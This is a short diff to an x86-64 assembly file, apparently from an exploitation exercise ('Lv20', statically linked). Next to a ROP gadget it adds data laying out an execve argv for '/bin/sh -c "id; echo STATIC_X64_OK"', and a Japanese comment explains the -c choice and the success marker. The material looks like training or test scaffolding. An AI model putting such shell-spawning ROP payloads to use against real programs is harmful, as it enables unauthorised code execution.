@@ -60,3 +60,31 @@ gadget_stack_page:
     pop     rdi
     and     rdi, -4096
     ret
+
+/* Lv20（静的リンク）用: execve に渡す "/bin/sh -c <コマンド>"。
+   -no-pie でリンクするので、どちらも絶対アドレスで埋め込まれる。
+
+   コマンドを -c で渡すのは、入力が read(2) のループで EOF まで来ているため。
+   stdin が閉じたあとの対話シェルは何も出来ないので、シェル自身に1回で
+   仕事をさせる（判定用の文字列もシェル側の出力として出てくる）。 */
+    .data
+    .p2align 3
+    .globl  binsh_cmd
+binsh_cmd:
+    .asciz  "/bin/sh"
+
+    .globl  arg_dashc
+arg_dashc:
+    .asciz  "-c"
+
+    .globl  arg_cmd
+arg_cmd:
+    .asciz  "id; echo STATIC_X64_OK"
+
+    .p2align 3
+    .globl  argv_exec
+argv_exec:
+    .quad   binsh_cmd
+    .quad   arg_dashc
+    .quad   arg_cmd
+    .quad   0
